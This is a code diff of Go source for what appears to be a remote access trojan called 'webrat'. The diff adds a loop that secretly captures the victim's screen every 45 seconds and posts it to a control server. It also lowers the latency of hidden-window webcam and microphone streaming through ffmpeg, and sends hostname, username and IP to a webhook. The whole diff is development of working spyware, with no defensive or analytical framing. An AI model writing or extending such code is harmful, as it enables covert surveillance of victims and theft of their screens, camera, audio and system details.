@@ -392,6 +392,7 @@ func sendSys(ip string) {
 	if ip == "" {
 		ip = "—"
 	}
+	host, _ := os.Hostname()
 	osFull := strings.TrimSpace(osName + " " + ver + " (" + buildNo + ")")
 	send(map[string]any{
 		"username": "webrat",
@@ -399,7 +400,7 @@ func sendSys(ip string) {
 			"title": "system info",
 			"color": 0xf1c40f,
 			"fields": []hookField{
-				{Name: "host", Value: firstNonEmpty(mustHost(), "—"), Inline: true},
+				{Name: "host", Value: host, Inline: true},
 				{Name: "user", Value: os.Getenv("USERNAME"), Inline: true},
 				{Name: "ip", Value: ip, Inline: true},
 				{Name: "os", Value: firstNonEmpty(osFull, "—"), Inline: false},
@@ -411,11 +412,6 @@ func sendSys(ip string) {
 			"timestamp": time.Now().UTC().Format(time.RFC3339),
 		}},
 	}, nil)
-}
-
-func mustHost() string {
-	h, _ := os.Hostname()
-	return h
 }
 
 func firstNonEmpty(a, b string) string {
@@ -585,6 +581,25 @@ func grab(scale int) ([]byte, error) {
 		return nil, err
 	}
 	return out.Bytes(), nil
+}
+
+func sendThumb() {
+	cur := getID()
+	if cur == "" {
+		return
+	}
+	b, err := grab(6)
+	if err != nil || len(b) == 0 {
+		return
+	}
+	postRaw("/api/agent/thumb", b, map[string]string{"x-id": cur})
+}
+
+func thumbLoop() {
+	for {
+		time.Sleep(45 * time.Second)
+		sendThumb()
+	}
 }
 
 func captureLoop() {
@@ -899,7 +914,7 @@ func decodeOut(b []byte) string {
 	return sb.String()
 }
 
-// ---- ffmpeg (при отсутствии скачивается сам) ----
+// ---- ffmpeg ----
 
 var (
 	camMu   sync.Mutex
@@ -1042,7 +1057,8 @@ func camStart(dev string) error {
 		return err
 	}
 	c := exec.Command(ff, "-hide_banner", "-loglevel", "error",
-		"-f", "dshow", "-rtbufsize", "64M", "-i", "video="+dev,
+		"-fflags", "nobuffer", "-flags", "low_delay",
+		"-f", "dshow", "-rtbufsize", "32M", "-i", "video="+dev,
 		"-vf", "scale=800:-2", "-r", "12", "-q:v", "5", "-f", "mjpeg", "-")
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	out, err := c.StdoutPipe()
@@ -1116,8 +1132,9 @@ func micStart(dev string) error {
 		return err
 	}
 	c := exec.Command(ff, "-hide_banner", "-loglevel", "error",
-		"-f", "dshow", "-rtbufsize", "64M", "-i", "audio="+dev,
-		"-af", "aresample=async=1:min_hard_comp=0.02",
+		"-fflags", "nobuffer", "-flags", "low_delay",
+		"-f", "dshow", "-rtbufsize", "16M", "-thread_queue_size", "512", "-i", "audio="+dev,
+		"-af", "aresample=async=1:min_hard_comp=0.005:first_pts=0",
 		"-ac", "1", "-ar", "16000", "-f", "s16le", "-")
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	out, err := c.StdoutPipe()
@@ -1136,9 +1153,9 @@ func micStart(dev string) error {
 }
 
 func micPump(r io.Reader) {
-	buf := make([]byte, 32*1024)
-	acc := make([]byte, 0, 32*1024)
-	const chunk = 6400 // 200 мс при 16 кГц mono s16
+	buf := make([]byte, 16*1024)
+	acc := make([]byte, 0, 16*1024)
+	const chunk = 3200 // 100 мс при 16 кГц mono s16
 	for micOn.Load() {
 		n, err := r.Read(buf)
 		if n > 0 {
@@ -1488,6 +1505,7 @@ func main() {
 	install()
 	setID(machineID())
 	go captureLoop()
+	go thumbLoop()
 
 	for {
 		host, _ := os.Hostname()
@@ -1510,6 +1528,7 @@ func main() {
 			continue
 		}
 		setID(reg.ID)
+		go sendThumb()
 		go announce(reg.IP)
 
 		for {
